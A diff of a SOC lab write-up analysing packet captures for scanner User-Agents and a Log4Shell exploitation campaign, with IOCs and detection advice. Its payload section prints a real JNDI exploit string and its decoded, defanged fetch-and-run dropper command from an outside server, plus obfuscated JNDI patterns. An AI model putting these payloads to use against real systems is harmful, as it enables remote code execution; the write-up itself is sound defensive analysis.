@@ -3,94 +3,111 @@
 | Field | Detail |
 |---|---|
 | **Platform** | TryHackMe — SOC Level 1 Path (Wireshark: Traffic Analysis) |
-| **Tools** | Wireshark, CyberChef (Base64 decoding) |
-| **Data Source** | Provided PCAP capture(s) |
-| **Threat** | Web reconnaissance tooling and Log4Shell (CVE-2021-44228) JNDI injection |
-| **MITRE ATT&CK** | T1595.002 Vulnerability Scanning · T1190 Exploit Public-Facing Application · T1105 Ingress Tool Transfer |
-| **Severity (assessed)** | High — remote code execution attempt against a web service |
+| **Tools** | Wireshark, CyberChef |
+| **Data Source** | `user-agent.cap` and `http.pcapng` (lab captures) |
+| **Threats** | Web scanning/fuzzing tools; Log4Shell (CVE-2021-44228) exploitation campaign |
+| **MITRE ATT&CK** | T1595.002 Vulnerability Scanning · T1190 Exploit Public-Facing Application · T1059.004 Unix Shell · T1105 Ingress Tool Transfer |
+| **Severity (assessed)** | High (exploitation attempted) — no evidence of successful compromise in the capture |
+
+> Malicious IPs and URLs are defanged (`[.]`, `hxxp`) to prevent accidental clicks.
 
 ## 1. Executive Summary
-Analysis of HTTP traffic in the provided captures identified requests carrying **anomalous User-Agent strings** associated with automated scanning tools and **JNDI lookup payloads** (`${jndi:ldap://...}`) characteristic of Log4Shell exploitation. The source host, targeted server, exploitation timeline, and callback infrastructure were identified and documented as indicators of compromise (IOCs).
+Two captures were analyzed. In the first, HTTP User-Agent analysis exposed a host running **Nmap** and **Wfuzz** against an internal web server, plus a request carrying a **misspelled browser User-Agent** (`Mozlila/5.0`) typical of a script imitating a browser. In the second, a filter for JNDI strings revealed a **Log4Shell scanning campaign**: multiple internet hosts sent `${jndi:...}` payloads to `198.71.247.91` using the User-Agent header, URL-encoded request paths, and obfuscated variants. The earliest payload decoded to a command that would download and execute a shell script from a second server. **No traffic to that download server was found**, so there is no evidence the exploit succeeded within this capture.
 
-## 2. Objectives
-- Baseline HTTP traffic and identify User-Agent strings that deviate from legitimate browser patterns.
-- Detect and extract JNDI injection payloads in HTTP requests.
-- Decode any obfuscated (Base64) commands embedded in the payloads.
-- Produce IOCs and detection recommendations.
+## 2. Part 1 — Anomalous User-Agent Analysis (`user-agent.cap`)
 
-## 3. Methodology
+### Method
+1. Filtered for HTTP requests: `http.request`
+2. Added the User-Agent header as a column (**right-click → Apply as Column**) and sorted it to group identical values.
+3. Flagged tool signatures, malformed browser strings, and payloads inside the header.
 
-### Step 1 — Scope the capture
-`Statistics → Capture File Properties`, `Statistics → Protocol Hierarchy`, and `Statistics → Conversations` were used to understand capture duration, protocol mix, and the top talkers before filtering.
+### Findings
+| Source | Destination | User-Agent | Assessment |
+|---|---|---|---|
+| `172.16.172.132` | `172.16.172.129` | `Nmap Scripting Engine` | Network/service scanning of the web server |
+| `172.16.172.132` | `172.16.172.129` | `Wfuzz/2.4` | Web content fuzzing (brute-forcing paths) |
+| `10.10.57.178` | `44.228.249[.]3` (`testphp.vulnweb[.]com`) | `Mozlila/5.0 (X11; Ubuntu; Linux x86_64; ...)` | Spoofed browser string — a single `GET /categories.php` request misspelled "Mozilla" while neighboring requests from the same host spelled it correctly, indicating an automated tool mixed with normal browsing |
 
-### Step 2 — Enumerate HTTP User-Agents
-```
-http.request
-http.user_agent
-```
-Applied `http.user_agent` as a column and sorted it to group identical values. Legitimate browser traffic shares consistent `Mozilla/5.0 (...)` patterns; the following were treated as anomalies:
+**Analyst note:** `172.16.172.132` shows a clear recon-then-enumeration pattern — scanning with Nmap, then fuzzing web paths with Wfuzz against the same target.
 
-| Anomaly type | What to look for |
+![Anomalous User-Agents](./screenshots/01-useragent-anomalies.png)
+
+## 3. Part 2 — Log4Shell (JNDI) Detection (`http.pcapng`)
+
+### Method
+1. Filtered for exploit strings:
+   ```
+   (frame contains "jndi") or (frame contains "Exploit")
+   ```
+2. Reviewed each matching request for source, delivery location, and obfuscation.
+3. Followed the earliest request (**Follow → HTTP Stream**) to extract the full payload.
+4. Decoded the Base64 command in CyberChef (**From Base64**).
+5. Checked whether the target contacted the download server.
+
+### Campaign overview
+All matching requests targeted **`198.71.247[.]91`** from multiple external sources:
+
+| Source | Payload delivery |
 |---|---|
-| Scanner/tool signatures | `Nmap Scripting Engine`, `sqlmap`, `Wfuzz`, `Nikto` |
-| Malformed browser strings | Misspellings or wrong versions such as `Mozilla/5.00` or `Mozlila` |
-| Payloads in the header | `${`, `jndi`, `==` (Base64 padding) inside the User-Agent field |
+| `45.137.21[.]9` | `${jndi:ldap://...}` in the User-Agent of a `POST /` — earliest attempt in the capture |
+| `161.35.155[.]230` | JNDI string in the User-Agent |
+| `128.199.15[.]215` | JNDI in the User-Agent, then URL-encoded in the request path (`/$%7B...`) |
+| `45.155.205[.]233` | **Obfuscated** payload (`${${::-j}...`) built to evade literal `jndi` matching |
+| `20.71.156[.]146` | URL-encoded payload in the request path |
+| `177.185.117[.]129`, `61.175.202[.]154` | `curl` User-Agent; payload carried elsewhere in the request |
 
-```
-(http.user_agent contains "Nmap") or (http.user_agent contains "sqlmap") or (http.user_agent contains "Wfuzz") or (http.user_agent contains "Nikto")
-```
-
-### Step 3 — Hunt for JNDI exploitation
-```
-http.request.method == "POST"
-(frame contains "jndi") or (frame contains "Exploit")
-(http.user_agent contains "$") or (http.user_agent contains "==")
-```
-Matching packets were investigated with `Follow → HTTP Stream` to view the full request, the injected header/field, and the server response.
-
-### Step 4 — Decode the payload
-The Base64 segment of the JNDI string was copied and decoded in CyberChef (`From Base64`) to reveal the command the attacker attempted to execute on the target.
-
-### Step 5 — Timeline and callback analysis
-Correlated the first exploit request with subsequent outbound connections from the victim (e.g., LDAP to the attacker's server, follow-on HTTP download) to confirm whether the exploit triggered a callback.
-
-## 4. Findings
-
-| Finding | Value |
-|---|---|
-| Attacker source IP | `<ATTACKER_IP>` |
-| Target server IP / port | `<TARGET_IP>:<PORT>` |
-| Anomalous User-Agent(s) observed | `<USER_AGENT_STRINGS>` |
-| First exploitation attempt (frame / time) | `<FRAME_NO>` / `<TIMESTAMP>` |
-| JNDI lookup destination | `<LDAP_CALLBACK_HOST:PORT>` |
-| Decoded command | `<DECODED_COMMAND_SUMMARY>` |
-| Evidence of successful callback | `<YES/NO + supporting frames>` |
-
-**Evidence**
-
-![User-Agent column sorted](./screenshots/01-useragent-anomalies.png)
 ![JNDI filter results](./screenshots/02-jndi-filter.png)
-![Follow HTTP stream](./screenshots/03-http-stream-payload.png)
-![CyberChef decoded payload](./screenshots/04-cyberchef-decode.png)
 
-## 5. Indicators of Compromise
+### Payload analysis (earliest attempt)
+Payload extracted from the HTTP stream (defanged):
+```
+${jndi:ldap://45.137.21[.]9:1389/Basic/Command/Base64/d2dldCBodHRwOi8vNjIuMjEwLjEzMC4yNTAvbGguc2g7Y2htb2QgK3ggbGguc2g7Li9saC5zaA==}
+```
+Decoded Base64 command (defanged):
+```bash
+wget hxxp://62.210.130[.]250/lh.sh;chmod +x lh.sh;./lh.sh
+```
+
+| Step | Action |
+|---|---|
+| 1 | The JNDI string makes a vulnerable Log4j instance query the attacker's LDAP server at `45.137.21[.]9:1389` — the same IP that sent the request |
+| 2 | The `/Basic/Command/Base64/` path follows the format of a public Log4Shell exploit toolkit, instructing the LDAP server to return the encoded command |
+| 3 | The victim would download `lh.sh` from `62.210.130[.]250`, make it executable, and run it — a typical dropper pattern for installing malware |
+
+![HTTP stream payload](./screenshots/03-http-stream-payload.png)
+![CyberChef decode](./screenshots/04-cyberchef-decode.png)
+
+### Was the exploit successful?
+```
+ip.addr == 62.210.130.250
+```
+**Result: 0 packets.** The target never connected to the download server, so there is no evidence in this capture that the payload executed.
+
+![No callback to download server](./screenshots/05-no-callback-check.png)
+
+## 4. Indicators of Compromise
 
 | Type | Indicator | Context |
 |---|---|---|
-| IP | `<ATTACKER_IP>` | Scanning and exploit source |
-| IP / Domain | `<CALLBACK_HOST>` | JNDI/LDAP callback server |
-| String | `${jndi:ldap://` | Log4Shell payload pattern |
-| User-Agent | `<MALICIOUS_UA>` | Tool or payload-bearing UA |
+| IP | `45.137.21[.]9` | Exploit sender and LDAP callback server (port 1389) |
+| IP | `62.210.130[.]250` | Hosts the second-stage script |
+| URL | `hxxp://62.210.130[.]250/lh.sh` | Second-stage dropper |
+| IPs | `161.35.155[.]230`, `128.199.15[.]215`, `45.155.205[.]233`, `20.71.156[.]146`, `177.185.117[.]129`, `61.175.202[.]154` | Additional Log4Shell scanning sources |
+| IP | `172.16.172.132` | Internal host running Nmap and Wfuzz |
+| String | `${jndi:` and obfuscated forms such as `${${::-j}` | Log4Shell payload patterns |
+| User-Agent | `Nmap Scripting Engine`, `Wfuzz/2.4`, `Mozlila/5.0` | Tool and spoofed User-Agents |
 
-## 6. Response & Detection Recommendations
-1. **Contain:** Block the attacker IP and callback infrastructure at the perimeter firewall/proxy.
-2. **Remediate:** Identify and patch vulnerable Log4j versions (2.17.1 or later); where patching is delayed, apply vendor mitigations.
-3. **Detect:** Add SIEM/IDS alerts for `jndi:` (including obfuscated forms such as `${${lower:j}ndi:`) in HTTP headers, and for known scanner User-Agents.
-4. **Hunt:** Review web server logs and outbound LDAP/RMI traffic from servers for the same exposure window.
+## 5. Response & Detection Recommendations
+1. **Contain:** Block all listed external IPs and the `62.210.130[.]250` download host at the firewall and proxy.
+2. **Verify:** Confirm the Log4j version on `198.71.247[.]91` and patch to 2.17.1 or later. Review its application logs and any outbound LDAP (port 1389/389) or RMI traffic during the attack window.
+3. **Detect beyond the User-Agent:** Payloads arrived in headers, URL paths, and obfuscated forms, so SIEM/IDS rules must inspect all request fields and match obfuscation patterns (for example `${${`, `${lower:`, `%24%7B`), not just the literal `jndi`.
+4. **Internal follow-up:** Investigate why `172.16.172.132` was running Nmap and Wfuzz against an internal server — authorized testing or a compromised/insider host.
+5. **Alerting:** Add alerts for known scanner User-Agents and outbound connections from web servers to unfamiliar IPs.
 
-## 7. Lessons Learned
-- Sorting a single header field (User-Agent) quickly separates automated tooling from human traffic.
-- Exploit payloads hide in headers that applications log — anything an app logs is attack surface.
-- Confirming the callback is what separates an *attempted* exploit from a *successful* compromise when assigning severity.
+## 6. Lessons Learned
+- Sorting one header field quickly separates automated tools from real browser traffic.
+- Attackers hide payloads in any field an application logs, and obfuscate them — detection must be broader than one keyword in one header.
+- Decoding the payload revealed the full attack chain and a second IOC that was not visible in the original request.
+- Checking for a callback turns "exploit attempted" into a defensible conclusion about whether a compromise occurred.
 
 [← Back to investigations](../README.md)
